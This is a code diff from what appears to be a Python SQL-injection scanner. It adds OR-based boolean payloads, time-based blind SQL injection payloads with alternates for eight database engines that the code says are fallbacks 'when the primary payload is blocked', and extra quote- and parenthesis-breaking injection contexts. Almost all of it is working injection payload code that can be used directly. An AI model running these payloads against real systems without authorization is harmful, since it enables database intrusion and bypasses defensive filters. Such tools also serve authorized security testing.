@@ -72,8 +72,8 @@ BOOLEAN_FINGERPRINTS: dict[str, str] = {
 }
 
 
-def boolean_payload(base: str, quote_char: str, cond: str) -> str:
-    return f"{base}{quote_char} AND {cond}-- -"
+def boolean_payload(base: str, quote_char: str, cond: str, op: str = "AND") -> str:
+    return f"{base}{quote_char} {op} {cond}-- -"
 
 
 # --- forced-error oracle ------------------------------------------------------
@@ -142,28 +142,83 @@ MONGODB_QUERY_OPERATORS = ["[$ne]=invalid", "[$regex]=.*"]
 
 # --- time-based blind ---------------------------------------------------------
 
-def time_payload(dbms: str, base: str, quote_char: str, n: int = 5) -> str | None:
+def time_payload(dbms: str, base: str, quote_char: str, n: int = 5,
+                 op: str = "AND") -> str | None:
     if dbms == "mysql":
-        return f"{base}{quote_char} AND SLEEP({n})-- -"
+        return f"{base}{quote_char} {op} SLEEP({n})-- -"
     if dbms == "postgresql":
-        return f"{base}{quote_char} AND (SELECT 1 FROM (SELECT pg_sleep({n}))x)-- -"
+        return f"{base}{quote_char} {op} (SELECT 1 FROM (SELECT pg_sleep({n}))x)-- -"
     if dbms == "mssql":
+        if op != "AND":
+            return None
         return f"{base}{quote_char}; WAITFOR DELAY '0:0:{n}'-- -"
     if dbms == "oracle":
-        return (f"{base}{quote_char} AND 1=(SELECT CASE WHEN (1=1) THEN "
+        return (f"{base}{quote_char} {op} 1=(SELECT CASE WHEN (1=1) THEN "
                 f"DBMS_PIPE.RECEIVE_MESSAGE('a',{n}) ELSE 1 END FROM dual)-- -")
     if dbms == "sqlite":
-        return (f"{base}{quote_char} AND "
+        return (f"{base}{quote_char} {op} "
                 f"(SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(300000000/2)))))==1-- -")
     if dbms == "redshift":
+        if op != "AND":
+            return None
         return f"{base}{quote_char}; SELECT pg_sleep({n})-- -"
     if dbms == "snowflake":
+        if op != "AND":
+            return None
         return f"{base}{quote_char}; SELECT SYSTEM$WAIT({n});--"
     if dbms == "bigquery":
+        if op != "AND":
+            return None
         # no sleep primitive in the skill — heavy computation via GENERATE_ARRAY
         return (f"{base}{quote_char}; SELECT COUNT(*) FROM "
                 f"UNNEST(GENERATE_ARRAY(1, 50000000));--")
     return None
+
+
+def time_payloads(dbms: str, base: str, quote_char: str, n: int = 5,
+                  op: str = "AND") -> list[str]:
+    """Primary time payload plus alternate syntactic forms for the same DBMS.
+
+    Alternates are used as fallbacks when the primary payload is blocked.
+    """
+    out: list[str] = []
+    p = time_payload(dbms, base, quote_char, n, op=op)
+    if p:
+        out.append(p)
+    if op == "OR" and dbms in ("mssql", "redshift", "snowflake", "bigquery"):
+        return out[:1]
+    if dbms == "mysql":
+        out.append(f"{base}{quote_char} {op} (SELECT 1 FROM (SELECT SLEEP({n}))x)-- -")
+        out.append(f"{base}{quote_char} {op} SLEEP({n})=0-- -")
+    elif dbms == "postgresql":
+        if op == "AND":
+            out.append(f"{base}{quote_char}; SELECT pg_sleep({n})-- -")
+        out.append(f"{base}{quote_char} {op} 1=(SELECT 1 FROM pg_sleep({n}))-- -")
+    elif dbms == "mssql":
+        out.append(f"{base}{quote_char};WAITFOR DELAY '0:0:{n}'-- -")
+        out.append(f"{base}{quote_char}; WAITFOR DELAY '00:00:{n:02d}'-- -")
+    elif dbms == "oracle":
+        out.append(f"{base}{quote_char} {op} 1=(SELECT 1 FROM "
+                   f"(SELECT DBMS_SESSION.SLEEP({n}) FROM dual))-- -")
+        out.append(f"{base}{quote_char} {op} 1=(SELECT 1 FROM "
+                   f"(SELECT DBMS_LOCK.SLEEP({n}) FROM dual))-- -")
+    elif dbms == "sqlite":
+        out.append(f"{base}{quote_char} {op} "
+                   f"(SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(150000000)))))=1-- -")
+    elif dbms == "redshift":
+        out.append(f"{base}{quote_char} {op} 1=(SELECT 1 FROM pg_sleep({n}))-- -")
+    elif dbms == "snowflake":
+        out.append(f"{base}{quote_char}; SELECT SYSTEM$WAIT({n}, 'SECONDS');--")
+    elif dbms == "bigquery":
+        out.append(f"{base}{quote_char}; SELECT COUNT(*) FROM "
+                   f"UNNEST(GENERATE_ARRAY(1, 25000000));--")
+    seen: set[str] = set()
+    uniq: list[str] = []
+    for x in out:
+        if x and x not in seen:
+            seen.add(x)
+            uniq.append(x)
+    return uniq
 
 
 def mysql_xor_polyglot(n: int = 5) -> str:
@@ -229,6 +284,13 @@ def condition_contexts(base: str) -> list[tuple[str, str]]:
     out.append((base, '"'))
     out.append((base + "%", "'"))
     out.append((base + "%", '"'))
+    # quote-free context for non-numeric values (expression / unquoted numeric slots)
+    if not base.strip().isdigit():
+        out.append((base, ""))
+    # parenthesis-closing contexts (IN (...), (col = ...), nested conditions)
+    out.append((base, ")"))
+    out.append((base, "')"))
+    out.append((base, '")'))
     return out
 
 
